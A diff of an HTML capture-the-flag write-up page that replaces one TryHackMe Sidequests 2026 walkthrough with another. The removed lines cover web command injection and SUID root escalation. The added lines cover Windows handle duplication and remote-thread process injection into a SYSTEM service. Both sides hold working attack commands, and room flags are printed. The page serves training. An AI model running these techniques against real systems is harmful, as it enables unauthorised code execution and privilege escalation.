@@ -3,11 +3,11 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>SQ1: The Unwinnable Game — THM Sidequests 2026 Writeup</title>
-<meta name="description" content="TryHackMe Sidequests 2026 writeup: forge a client-side HMAC score, exploit command injection in a file-recovery endpoint, derive a deterministic operator password, and abuse an insecure maintenance runner to get root.">
+<title>SQ4: Hand-Me-Down — THM Sidequests 2026 Writeup</title>
+<meta name="description" content="TryHackMe Sidequests 2026 writeup: mine a Windows crash dump for the user flag, flip a debug-log switch, inherit a SYSTEM process handle from a Windows service tray, duplicate it with PROCESS_ALL_ACCESS, and inject a remote thread to read the root flag.">
 <meta name="theme-color" content="#f2f1ee" media="(prefers-color-scheme: light)">
 <meta name="theme-color" content="#0b0b0c" media="(prefers-color-scheme: dark)">
-<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930">
+<link rel="icon" href="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729">
 <script>
 (function(){ try{ var t=localStorage.getItem('aoc-theme'); if(t==='light'||t==='dark') document.documentElement.dataset.theme=t; }catch(e){} })();
 </script>
@@ -81,6 +81,7 @@ img,svg{display:block}a{color:inherit}
 .iconcell{display:flex;width:48px;align-items:center;justify-content:center;border:0;border-left:1px solid var(--line);color:var(--muted);background:none;cursor:pointer;text-decoration:none;transition:background-color .12s,color .12s}
 .iconcell:hover{background:var(--invert-bg);color:var(--invert-fg)}
 .iconcell svg{width:16px;height:16px}
+.cell-mobile{display:flex}@media(min-width:768px){.cell-mobile{display:none}}
 .cell-burger{display:flex}@media(min-width:1024px){.cell-burger{display:none}}
 .cell-burger.open{background:var(--invert-bg);color:var(--invert-fg)}
 .hdr-cta{height:100%;padding:8px 20px;border:0;border-left:1px solid var(--line)}
@@ -227,13 +228,15 @@ footer{border-top:1px solid var(--line)}
 <header class="hdr">
   <div class="hdr-in">
     <div class="hdr-left">
-      <a class="brand-cell" href="aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
-        <img src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 icon">
-        <span class="hud">Sidequests 2026 · SQ1</span>
+      <a class="brand-cell" href="../aocsidequest2026.html" aria-label="Sidequests 2026 Hub">
+        <img src="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729" alt="TryHackMe Sidequests 2026 SQ4 icon">
+        <span class="hud">Sidequests 2026 · SQ4</span>
       </a>
       <nav class="mainnav" aria-label="Main">
         <ul>
-          <li><a class="navlink" href="aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
+          <li><a class="navlink" href="../aocsidequest2026.html"><span>Sidequests Hub</span></a></li>
+          <li><a class="navlink" href="../tryhackme.html"><span>THM Walkthroughs</span></a></li>
+          <li><a class="navlink" href="../CTFs.html"><span>CTFs</span></a></li>
           <li><a class="navlink" href="#highlights"><span>Concepts</span></a></li>
           <li><a class="navlink" href="#walkthrough"><span>Walkthrough</span></a></li>
           <li><a class="navlink" href="#chain"><span>Exploit Chain</span></a></li>
@@ -243,7 +246,7 @@ footer{border-top:1px solid var(--line)}
     </div>
     <div class="hdr-right">
       <div class="right-cluster">
-          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch Room</a>
+          <a class="btn btn-primary hdr-cta" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">Launch Room</a>
         </div>
         <button class="iconcell theme-btn" aria-label="Toggle color theme"></button>
       <button class="iconcell cell-burger" id="menuBtn" aria-label="Open main menu" aria-expanded="false">
@@ -255,14 +258,16 @@ footer{border-top:1px solid var(--line)}
 
 <div class="mmenu" id="mmenu" hidden>
   <nav aria-label="Mobile">
-    <a class="mlink" href="aocsidequest2026.html">Sidequests Hub</a>
+    <a class="mlink" href="../aocsidequest2026.html">Sidequests Hub</a>
+    <a class="mlink" href="../tryhackme.html">THM Walkthroughs</a>
+    <a class="mlink" href="../CTFs.html">CTFs</a>
     <a class="mlink" href="#highlights">Concepts</a>
     <a class="mlink" href="#walkthrough">Walkthrough</a>
     <a class="mlink" href="#chain">Exploit Chain</a>
     <a class="mlink" href="#answers"><span class="chip">Flags</span></a>
   </nav>
   <div class="mmenu-spacer"></div>
-  <a class="mmenu-cta" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">Launch TryHackMe Room</a>
+  <a class="mmenu-cta" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">Launch TryHackMe Room</a>
 </div>
 
 <main id="main">
@@ -273,8 +278,8 @@ footer{border-top:1px solid var(--line)}
       <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
       <div class="eyebrow">
         <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>The Unwinnable Game</p>
-          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ1 Writeup</p>
+          <p class="hud muted"><span class="faint">01</span><span class="faint" aria-hidden="true"> / </span>Hand-Me-Down</p>
+          <p class="hud faint rhs">TryHackMe Sidequests 2026 · SQ4 Writeup</p>
         </div>
       </div>
 
@@ -283,16 +288,16 @@ footer{border-top:1px solid var(--line)}
           <img src="https://cdn-images.tryhackme.com/room-icons/62ff64c3c859dc0042b2b9f6-1795714618181" alt="" loading="eager" decoding="async" referrerpolicy="no-referrer">
         </div>
         <div class="app-badge" data-reveal>
-          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/6093e17fa004d20049b6933e-1796019603930" alt="TryHackMe Sidequests 2026 SQ1 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
+          <img class="app-icon" src="https://cdn-images.tryhackme.com/room-icons/66704dd0e54a1f39bff7b1a1-1795776622729" alt="TryHackMe Sidequests 2026 SQ4 Room Logo" loading="eager" decoding="async" referrerpolicy="no-referrer">
           <div class="app-name-row">
-            <span class="num-pill">SQ1</span>
-            <span class="app-wordmark">Unwinnable<span>Game</span></span>
+            <span class="num-pill">SQ4</span>
+            <span class="app-wordmark">Hand-Me-<span>Down</span></span>
           </div>
         </div>
 
-        <h1 data-reveal>Nobody beats the <span class="app-hl">Yeti's</span> game.</h1>
+        <h1 data-reveal>A SYSTEM handle, <span class="app-hl">handed down</span>.</h1>
         <p class="hero-sub" data-reveal>
-          The Unwinnable Game is the start of Sidequests 2026 — a Bandit Yeti whack-a-mole game that can't be won honestly. Forge the client-side signature, break into the relay through command injection, and ride a deterministic password straight to root.
+          Sheriff Hashley has a jumpbox nobody can get into and a contractor nobody can reach — but the Device Health service does the hard part for you. It inherits its own SYSTEM process handle to a low-privilege tray, and that handle is all you need.
         </p>
 
         <div class="hero-actions" data-reveal>
@@ -305,27 +310,27 @@ footer{border-top:1px solid var(--line)}
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
               <span>Copy First Flag</span>
             </button>
-            <a class="btn btn-outline" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">
+            <a class="btn btn-outline" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M7 7h10v10"/><path d="M7 17 17 7"/></svg>
               TryHackMe Room
             </a>
           </div>
-          <p class="hud faint">HMAC Forgery &middot; Command Injection &middot; Deterministic Creds &middot; Insecure Task Runner &middot; Root</p>
+          <p class="hud faint">Crash Dump Secrets &middot; Debug Switch &middot; Handle Inheritance &middot; Handle Duplication &middot; SYSTEM</p>
           <div class="share">
             <span class="hud share-label">Share</span>
             <button class="btn btn-share" id="copyRoomBtn" type="button">
               <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
               <span id="copyRoomLabel" aria-live="polite">Copy room link</span>
             </button>
-            <a class="btn btn-share" href="https://tryhackme.com/room/sq1-the-unwinnable-game-se4d" target="_blank" rel="noopener">THM</a>
+            <a class="btn btn-share" href="https://tryhackme.com/room/sq4-hand-me-down-t18" target="_blank" rel="noopener">THM</a>
           </div>
         </div>
       </div>
 
       <figure class="showcase">
         <div class="showcase-bar">
-          <figcaption class="hud faint">Cypher Stream Relay &middot; Attack Summary</figcaption>
-          <p class="hud faint">relay &rarr; operator &rarr; root</p>
+          <figcaption class="hud faint">Timberline Device Health &middot; Attack Summary</figcaption>
+          <p class="hud faint">dump &rarr; handle &rarr; SYSTEM</p>
         </div>
         <div class="showcase-stage">
           <span aria-hidden="true" class="tick tick-in-tl"></span>
@@ -333,32 +338,32 @@ footer{border-top:1px solid var(--line)}
           <span aria-hidden="true" class="tick tick-in-bl"></span>
           <span aria-hidden="true" class="tick tick-in-br"></span>
           <div class="pipeline-box">
-            <p class="hud app-hl">Five-Stage Compromise &middot; relay (uid 1001) &rarr; operator (uid 1002) &rarr; root</p>
+            <p class="hud app-hl">Five-Stage Compromise &middot; testuser &rarr; tray handle &rarr; LocalSystem</p>
             <div class="pipeline-grid">
               <div class="pcell">
-                <p class="hud faint">01 · Secret</p>
-                <p class="v">game.js</p>
-                <p>HMAC key shipped to the client, lets any score be signed.</p>
+                <p class="hud faint">01 &middot; Leak</p>
+                <p class="v">svchost.dmp</p>
+                <p>A crashing config parser leaves the licence key in a readable crash dump.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">02 · RCE</p>
-                <p class="v">/api/recover</p>
-                <p>Household field dropped straight into a shell command.</p>
+                <p class="hud faint">02 &middot; Trigger</p>
+                <p class="v">TDHADEBUG.log</p>
+                <p>A writable log directory flips the service into debug mode.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">03 · Creds</p>
-                <p class="v">keygen.py</p>
-                <p>Operator password = sha256(hostname + fixed salt)[:16].</p>
+                <p class="hud faint">03 &middot; Hand-off</p>
+                <p class="v">ExtStartSession</p>
+                <p>The SYSTEM service passes its own process handle to the tray.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">04 · Runner</p>
-                <p class="v">cron (root)</p>
-                <p>Executes any file operator drops in its maintenance queue.</p>
+                <p class="hud faint">04 &middot; Dup</p>
+                <p class="v">DuplicateHandle</p>
+                <p>The tray's handle yields PROCESS_ALL_ACCESS to SYSTEM.</p>
               </div>
               <div class="pcell">
-                <p class="hud faint">05 · Root</p>
-                <p class="v">SUID bash</p>
-                <p>Dropped script sets the SUID bit &rarr; <code>bash -p</code>.</p>
+                <p class="hud faint">05 &middot; SYSTEM</p>
+                <p class="v">WinExec</p>
+                <p>Remote thread runs cmd.exe as <code>nt authority\system</code>.</p>
               </div>
             </div>
           </div>
@@ -375,7 +380,7 @@ footer{border-top:1px solid var(--line)}
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">02</span><span class="faint" aria-hidden="true"> / </span>Concepts</p>
-          <p class="hud faint rhs">Web App &amp; Linux Privesc Fundamentals</p>
+          <p class="hud faint rhs">Windows Services, Handles &amp; Process Injection</p>
         </div>
       </div>
 
@@ -386,33 +391,33 @@ footer{border-top:1px solid var(--line)}
       <ol class="grid-3">
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">01</p></div>
-          <h3>Client-Side Trust</h3>
-          <p>Any secret shipped in JavaScript — <code>SCORE_SECRET</code> included — is public the moment it reaches the browser.</p>
+          <h3>Crash Dumps Remember</h3>
+          <p>A full-memory dump captures strings, environment variables, and secrets that were never meant to leave the service — <code>strings64</code> is often enough.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">02</p></div>
-          <h3>HMAC Signatures</h3>
-          <p>A valid signature only proves possession of the key, not that the score was earned honestly — if the key leaks, so does the win.</p>
+          <h3>Debug Flags as Attack Surface</h3>
+          <p>A behaviour switch that only checks whether a file exists in a user-writable directory is a privilege boundary you can move with <code>echo</code>.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">03</p></div>
-          <h3>OS Command Injection</h3>
-          <p>User input concatenated into a shell string lets <code>;</code>, <code>|</code>, and <code>$()</code> chain arbitrary commands onto the intended one.</p>
+          <h3>Handles Are Capabilities</h3>
+          <p>Passing a process handle across a privilege boundary delegates every right baked into it. Inheritance is a design decision — and here it is the vulnerability.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">04</p></div>
-          <h3>Deterministic Secrets</h3>
-          <p>Deriving a password from <code>hash(hostname + fixed_salt)</code> means it never changes across re-deployments — "no state to lose" also means no entropy to protect.</p>
+          <h3>Access Mask Misconception</h3>
+          <p><code>OpenProcess</code> may be blocked for a standard user, but <code>DuplicateHandle</code> on an inherited handle can grant <code>PROCESS_ALL_ACCESS</code> without ever touching the target directly.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
-          <h3>Insecure Task Runners</h3>
-          <p>A root-owned process that blindly executes anything an unprivileged account drops into a watched folder is a privilege-escalation primitive in disguise.</p>
+          <h3>Remote Thread Injection</h3>
+          <p><code>VirtualAllocEx</code> + <code>WriteProcessMemory</code> + <code>CreateRemoteThread</code> turns a duplicated process handle into code execution in another process.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
-          <h3>SUID Abuse</h3>
-          <p>Setting the SUID bit on <code>/bin/bash</code> from a root context, then running <code>bash -p</code>, keeps the effective UID at root in the shell.</p>
+          <h3>Shared Service Design</h3>
+          <p>One <code>svchost.exe -k TimberlineGroup</code> hosts the service, while a per-session tray runs as the logged-on user — a natural place for a privileged hand-off.</p>
         </li>
       </ol>
     </div>
@@ -426,7 +431,7 @@ footer{border-top:1px solid var(--line)}
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
-          <p class="hud faint rhs">AttackBox &middot; Cypher Stream Relay</p>
+          <p class="hud faint rhs">RDP &middot; Timberline Device Health</p>
         </div>
       </div>
 
@@ -436,133 +441,157 @@ footer{border-top:1px solid var(--line)}
 
       <div class="walk-grid">
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Recon</span></div>
-          <h3>Pull the Game's Source</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Foothold</span></div>
+          <h3>Log In to the Jumpbox</h3>
           <p>
-            <span class="inline-code">curl</span> the relay's <span class="inline-code">/static/game.js</span>. It hardcodes <strong>SCORE_SECRET</strong> and posts <span class="inline-code">{score, sig}</span> to <span class="inline-code">/api/score</span> — the comment in <span class="inline-code">app.py</span> even says the leak is the point.
+            RDP to the box as <strong>testuser</strong> with the supplied password. The account is only a member of <span class="inline-code">Remote Desktop Users</span> and holds <span class="inline-code">SeChangeNotifyPrivilege</span> plus <span class="inline-code">SeIncreaseWorkingSetPrivilege</span> — no admin rights, no <span class="inline-code">SeImpersonate</span>.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Forge the win</span></div>
-          <h3>Sign a Winning Score</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Recon</span></div>
+          <h3>Find the Health Service</h3>
           <p>
-            Compute <span class="inline-code">HMAC-SHA256(SCORE_SECRET, "100")</span> locally, then POST it straight to <span class="inline-code">/api/score</span> with <span class="inline-code">curl -c cookies.txt</span> so the winning session is saved for every request after.
+            <span class="inline-code">TimberlineDHS</span> runs as <strong>LocalSystem</strong> through <span class="inline-code">svchost.exe -k TimberlineGroup</span>. Its core DLL sits under <span class="inline-code">C:\Program Files\Timberline Systems\Device Health\core</span>, with writable data in <span class="inline-code">ProgramData\...\logs</span>.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">First flag</span></div>
-          <h3>Open the Vault</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">User flag</span></div>
+          <h3>Mine the Crash Dump</h3>
           <p>
-            Replay the saved cookie against <span class="inline-code">/vault</span>. The page drops the first flag and exposes a <strong>file recovery</strong> form that POSTs a <span class="inline-code">household</span> value to <span class="inline-code">/api/recover</span>.
+            The config parser blows its stack (<span class="inline-code">FAST_FAIL_STACK_COOKIE_CHECK_FAILURE</span>), leaving <span class="inline-code">crashdumps\svchost.exe.4392.dmp</span>. Unicode strings in the dump expose <strong>TDHA_LICENCE_KEY</strong> and the flag.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">RCE</span></div>
-          <h3>Inject Into the Recovery Script</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">Confirm</span></div>
+          <h3>Check the Agent Config</h3>
           <p>
-            <span class="inline-code">app.py</span> builds <span class="inline-code">"/opt/cypher-stream/recover.sh " + household</span> and runs it with <span class="inline-code">shell=True</span>. Appending <span class="inline-code">; id</span> or <span class="inline-code">| id</span> to <span class="inline-code">household</span> executes as <strong>relay</strong> (uid 1001).
+            <span class="inline-code">LoadAgentConfig</span> parses <span class="inline-code">C:\ProgramData\...\config\agent.conf</span> and exports <span class="inline-code">TDHA_LICENCE_KEY</span>. The directory is locked to the user, but once you are SYSTEM the same <strong>LicenceKey</strong> value confirms the dump.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Loot &amp; notes</span></div>
-          <h3>Grab Flags &amp; Read History</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Trigger</span></div>
+          <h3>Flip the Debug Switch</h3>
           <p>
-            Use the injection to <span class="inline-code">cat</span> <strong>user.txt</strong> and <strong>flag_enum.txt</strong>, then <span class="inline-code">.bash_history</span> — it shows a previous session running <span class="inline-code">keygen.py</span> and <span class="inline-code">su operator</span>.
+            <span class="inline-code">IsDebugLoggingEnabled</span> only checks for <span class="inline-code">logs\TDHADEBUG.log</span>. The <span class="inline-code">logs</span> directory is writable by Users, so creating that file pushes the service into debug mode.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Deterministic creds</span></div>
-          <h3>Derive the Operator Password</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Hand-off</span></div>
+          <h3>Restart the Tray, Inherit the Handle</h3>
           <p>
-            <span class="inline-code">keygen.py</span> builds the password as <span class="inline-code">sha256(hostname + "ransommit-cypher-2026")[:16]</span>. Grab the hostname over the injection, then compute the same digest locally.
+            In debug mode <span class="inline-code">ExtStartSession</span> loads <span class="inline-code">TimberlineHealthExt.dll</span> and launches the tray as the interactive user — handing over a handle to the service's own <strong>SYSTEM process</strong>. Kill the tray and the service relaunches it.
           </p>
         </article>
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Pivot</span></div>
-          <h3>Become Operator, Drop a Payload</h3>
+          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Duplicate</span></div>
+          <h3>Clone the SYSTEM Handle</h3>
           <p>
-            Pipe the derived password into <span class="inline-code">su operator -c '...'</span> through the injection to copy a one-line script (<span class="inline-code">chmod u+s /bin/bash</span>) into <span class="inline-code">/home/operator/maintenance/</span>.
+            <span class="inline-code">handle64</span> shows the tray holding <span class="inline-code">Process svchost.exe(PID)</span>. From testuser, open the tray with <span class="inline-code">PROCESS_DUP_HANDLE</span> and duplicate that handle with <span class="inline-code">PROCESS_ALL_ACCESS</span> — no admin token required.
           </p>
         </article>
         <article class="wcard" data-reveal>
           <div class="wcard-head"><span class="hud app-hl">Step 08</span><span class="hud faint">Root</span></div>
-          <h3>Let Root Run It For You</h3>
+          <h3>Inject and Take the Flag</h3>
           <p>
-            <span class="inline-code">relay-maintenance-runner.py</span> runs as root and executes anything owned by operator in that folder. Seconds later <span class="inline-code">/bin/bash</span> is SUID — <span class="inline-code">bash -p</span> reads <strong>root.txt</strong> and <strong>operator.txt</strong>.
+            Allocate memory in the SYSTEM process, write your command, and start a remote thread at <span class="inline-code">WinExec</span>. <span class="inline-code">whoami</span> returns <strong>nt authority\system</strong>, and the Administrator's desktop yields the root flag.
           </p>
         </article>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">Forge &amp; Submit a Winning Score</span>
-          <button class="copy-btn" type="button" data-copy-target="forge-code">Copy</button>
+          <span class="hud">Recon &middot; Service, Writable Paths, Crash Dumps</span>
+          <button class="copy-btn" type="button" data-copy-target="recon-code">Copy</button>
         </div>
-        <pre id="forge-code"><span class="cmt"># sign a round-number score with the leaked client-side secret</span>
-<span class="prompt">$</span> SIG=$(python3 -c "
-import hmac, hashlib
-secret = 'yeti-loves-round-numbers'
-score = '100'
-print(hmac.new(secret.encode(), score.encode(), hashlib.sha256).hexdigest())
-")
+        <pre id="recon-code"><span class="cmt"># the service runs as LocalSystem inside a shared svchost</span>
+<span class="prompt">C:\&gt;</span> sc qc TimberlineDHS
+SERVICE_NAME: TimberlineDHS
+        TYPE               : 20  WIN32_SHARE_PROCESS
+        START_TYPE         : 2   AUTO_START
+        BINARY_PATH_NAME   : C:\Windows\System32\svchost.exe -k TimberlineGroup
+        SERVICE_START_NAME : LocalSystem
 
-<span class="cmt"># submit it and save the winning session cookie</span>
-<span class="prompt">$</span> curl -s -c cookies.txt -X POST http://TARGET:31337/api/score \
-    -H "Content-Type: application/json" \
-    -d "{\"score\": 100, \"sig\": \"$SIG\"}"
-{"message":"That's... not supposed to happen.","ok":true,"won":true}</pre>
+<span class="cmt"># ProgramData layout: logs is writable, config/core are not</span>
+<span class="prompt">C:\&gt;</span> icacls "C:\ProgramData\Timberline Systems\Device Health\logs"
+... BUILTIN\Users:(W) ...
+
+<span class="prompt">C:\&gt;</span> dir "C:\ProgramData\Timberline Systems\Device Health\crashdumps"
+svchost.exe.4392.dmp</pre>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">Command Injection &rarr; Loot &amp; Hostname</span>
-          <button class="copy-btn" type="button" data-copy-target="inj-code">Copy</button>
+          <span class="hud">User Flag out of the Crash Dump</span>
+          <button class="copy-btn" type="button" data-copy-target="dump-code">Copy</button>
         </div>
-        <pre id="inj-code"><span class="cmt"># confirmed RCE as uid 1001 (relay)</span>
-<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
-    -H "Content-Type: application/x-www-form-urlencoded" \
-    --data-urlencode "household=test; id"
-uid=1001(relay) gid=1001(relay) groups=1001(relay)
+        <pre id="dump-code"><span class="cmt"># -u for UTF-16 strings; the licence key is stored as an environment value</span>
+<span class="prompt">C:\&gt;</span> strings64.exe -accepteula -u -n 6 ^
+      "C:\ProgramData\Timberline Systems\Device Health\crashdumps\svchost.exe.4392.dmp" ^
+      | findstr THM
+TDHA_LICENCE_KEY=THM{cr4sh_dump5_n3v3r_f0rg3t}
 
-<span class="cmt"># pull the loot that feeds the next stage</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /home/relay/user.txt"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/flag_enum.txt"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; cat /opt/cypher-stream/keygen.py"
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; hostname"
-tryhackme-2404</pre>
+<span class="cmt"># the same value is in agent.conf (readable once you are SYSTEM)</span>
+AssetTag=TBL-004821
+Site=Cypher Stream Utility District
+ManagedBy=Timberline Systems
+LicenceKey=THM{cr4sh_dump5_n3v3r_f0rg3t}</pre>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">Deterministic Password &rarr; Operator &rarr; SUID Root</span>
-          <button class="copy-btn" type="button" data-copy-target="priv-code">Copy</button>
+          <span class="hud">Debug Switch &rarr; Handed-Down Handle</span>
+          <button class="copy-btn" type="button" data-copy-target="debug-code">Copy</button>
         </div>
-        <pre id="priv-code"><span class="cmt"># keygen.py: password = sha256(hostname + ROTATION_SALT)[:16]</span>
-<span class="prompt">$</span> python3 -c "
-import hashlib
-hostname = 'tryhackme-2404'
-salt = 'ransommit-cypher-2026'
-print(hashlib.sha256((hostname + salt).encode()).hexdigest()[:16])
-"
-88986b5ea2e6d9c5
+        <pre id="debug-code"><span class="cmt"># 1. flip debug logging on (Users can write here)</span>
+<span class="prompt">C:\&gt;</span> echo debug &gt; "C:\ProgramData\Timberline Systems\Device Health\logs\TDHADEBUG.log"
 
-<span class="cmt"># base64 a tiny payload to sidestep quoting through curl -> shell -> su</span>
-<span class="prompt">$</span> PAYLOAD=$(echo -e '#!/bin/bash\nchmod u+s /bin/bash' | base64 -w0)
+<span class="cmt"># 2. force a fresh tray so ExtStartSession runs again</span>
+<span class="prompt">C:\&gt;</span> taskkill /IM TimberlineHealthTray.exe /F
 
-<span class="cmt"># write it into operator's watched maintenance folder via su</span>
-<span class="prompt">$</span> curl -s -b cookies.txt -X POST http://TARGET:31337/api/recover \
-    -H "Content-Type: application/x-www-form-urlencoded" \
-    --data-urlencode "household=test; mkdir -p /tmp/x; echo $PAYLOAD | base64 -d > /tmp/x/pwn.sh; \
-      echo 88986b5ea2e6d9c5 | su operator -c 'cp /tmp/x/pwn.sh /home/operator/maintenance/pwn.sh && \
-      chmod +x /home/operator/maintenance/pwn.sh'"
+<span class="cmt"># 3. the new tray (still testuser) inherited the SYSTEM process handle</span>
+<span class="prompt">C:\&gt;</span> handle64.exe -accepteula -p &lt;trayPID&gt; -a | findstr /i "Process"
+  268: Process       svchost.exe(2344)</pre>
+      </div>
 
-<span class="cmt"># root's maintenance runner picks it up within seconds</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; ls -la /bin/bash"
--rwsr-xr-x 1 root root 1446024 /bin/bash
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud">Duplicate the Handle &rarr; Remote Thread</span>
+          <button class="copy-btn" type="button" data-copy-target="inject-code">Copy</button>
+        </div>
+        <pre id="inject-code"><span class="cmt"># PowerShell + P/Invoke: duplicate handle 0x268 with full access</span>
+$tray = Get-Process TimberlineHealthTray
+$ht   = [K]::OpenProcess(0x40, $false, $tray.Id)          <span class="cmt"># PROCESS_DUP_HANDLE</span>
+[K]::DuplicateHandle($ht, [IntPtr]0x268, [K]::GetCurrentProcess(),
+                     [ref]$hSvc, 0x1FFFFF, $false, 2)     <span class="cmt"># PROCESS_ALL_ACCESS</span>
 
-<span class="cmt"># and root is yours</span>
-<span class="prompt">$</span> curl ... --data-urlencode "household=test; /bin/bash -p -c 'cat /root/root.txt'"
-THM{the_yeti_trusted_too_soon}</pre>
+<span class="cmt"># write a command string into svchost and run it via WinExec</span>
+$cmd  = 'C:\Windows\System32\cmd.exe /c whoami &gt; C:\Users\Public\sys1.txt'
+$mem  = [K]::VirtualAllocEx($hSvc, 0, $cmd.Length, 0x3000, 0x04)
+$w    = [IntPtr]::Zero
+[K]::WriteProcessMemory($hSvc, $mem, [Text.Encoding]::ASCII.GetBytes($cmd), $cmd.Length, [ref]$w)
+$winExec = [K]::GetProcAddress([K]::GetModuleHandle('kernel32.dll'), 'WinExec')
+[K]::CreateRemoteThread($hSvc, 0, 0, $winExec, $mem, 0, [ref]$tid)
+
+<span class="cmt"># the injected cmd runs as the service account</span>
+<span class="prompt">C:\&gt;</span> type C:\Users\Public\sys1.txt
+nt authority\system</pre>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud">Read the Root Flag</span>
+          <button class="copy-btn" type="button" data-copy-target="root-code">Copy</button>
+        </div>
+        <pre id="root-code"><span class="cmt"># same trick, different command: the Administrator's desktop</span>
+$cmd = 'C:\Windows\System32\cmd.exe /c type ^
+        C:\Users\Administrator\Desktop\flag.txt ^
+        &gt; C:\Users\Public\root.txt'
+
+<span class="prompt">C:\&gt;</span> dir C:\Users\Administrator\Desktop
+11/22/2026  09:20 PM                29 flag.txt
+
+<span class="prompt">C:\&gt;</span> type C:\Users\Public\root.txt
+THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
       </div>
 
       <div id="chain" class="table-wrap">
@@ -577,34 +606,34 @@ THM{the_yeti_trusted_too_soon}</pre>
           </thead>
           <tbody>
             <tr>
-              <td><strong>1 &middot; Forge</strong></td>
-              <td>Secret shipped to client</td>
-              <td><code>static/game.js</code> &middot; <code>SCORE_SECRET</code></td>
-              <td><span class="tag-cell warn">Any score signable</span></td>
+              <td><strong>1 &middot; Leak</strong></td>
+              <td>Crash dump keeps secrets in memory</td>
+              <td><code>crashdumps\svchost.exe.4392.dmp</code></td>
+              <td><span class="tag-cell ok">User flag</span></td>
             </tr>
             <tr>
-              <td><strong>2 &middot; Foothold</strong></td>
-              <td>OS command injection</td>
